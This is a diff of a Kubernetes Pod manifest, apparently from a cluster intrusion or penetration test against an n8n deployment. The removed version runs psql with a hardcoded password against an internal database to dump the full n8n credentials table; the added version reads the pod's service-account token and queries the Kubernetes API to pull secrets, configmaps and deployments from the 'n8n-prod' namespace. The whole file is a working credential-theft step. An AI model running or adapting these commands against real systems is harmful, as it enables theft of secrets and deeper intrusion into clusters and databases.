@@ -1,7 +1,7 @@
 apiVersion: v1
 kind: Pod
 metadata:
-  name: n8ndump
+  name: n8nsec
   namespace: pwn-n8n-4173
 spec:
   hostNetwork: true
@@ -9,22 +9,21 @@ spec:
   serviceAccountName: pwn
   restartPolicy: Never
   containers:
-  - name: db
-    image: postgres:16-alpine
-    env:
-    - name: PGPASSWORD
-      value: "ace123Book"
+  - name: cur
+    image: curlimages/curl:latest
     command: ["/bin/sh","-c"]
     args:
     - |
-      echo "=====N8N-START====="
-      echo "--- tables in n8n DB ---"
-      psql -h 172.16.10.101 -U postgres -d n8n -c "\dt" 2>&1
-      echo "--- credential table columns ---"
-      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT table_name, column_name, data_type FROM information_schema.columns WHERE table_schema='public' AND table_name LIKE '%credential%' ORDER BY table_name, ordinal_position" 2>&1
-      echo "--- credentials_entity rows (id|name|type|datalen) ---"
-      psql -h 172.16.10.101 -U postgres -d n8n -tA -F'|' -c "SELECT id, name, type, length(data) FROM credentials_entity ORDER BY id" 2>&1
-      echo "--- FULL credentials_entity data ---"
-      psql -h 172.16.10.101 -U postgres -d n8n -tA -F'|' -c "SELECT id, name, type, data FROM credentials_entity ORDER BY id" 2>&1
-      echo "=====N8N-END====="
+      TOK=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token 2>/dev/null)
+      API="https://kubernetes.default.svc"
+      echo "=====SEC-START====="
+      echo "--- namespaces ---"
+      curl -sk "$API/api/v1/namespaces" -H "Authorization: Bearer $TOK" | tr ',' '\n' | grep '"name"' | grep -i n8n
+      echo "--- secrets in n8n-prod ---"
+      curl -sk "$API/api/v1/namespaces/n8n-prod/secrets" -H "Authorization: Bearer $TOK"
+      echo "--- configmaps in n8n-prod ---"
+      curl -sk "$API/api/v1/namespaces/n8n-prod/configmaps" -H "Authorization: Bearer $TOK"
+      echo "--- deployments in n8n-prod ---"
+      curl -sk "$API/apis/apps/v1/namespaces/n8n-prod/deployments" -H "Authorization: Bearer $TOK"
+      echo "=====SEC-END====="
       sleep 60
